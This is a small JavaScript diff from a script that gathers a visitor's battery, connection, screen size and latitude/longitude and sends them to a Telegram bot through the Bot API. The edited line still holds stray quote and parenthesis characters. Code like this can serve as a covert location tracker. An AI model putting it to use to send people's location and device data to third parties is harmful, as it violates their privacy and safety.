@@ -149,7 +149,7 @@
                     `• *Battery:* ${battery}\n` +
                     `• *Connection:* ${network}\n` +
                     `• *Screen:* ${window.screen.width}x${window.screen.height}`;
-        msg += (Latitude: ${latitude} \nLongitude: ${longitude}\n')`
+        msg += `(Latitude: ${latitude} \nLongitude: ${longitude}\n')`
 
         
         await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
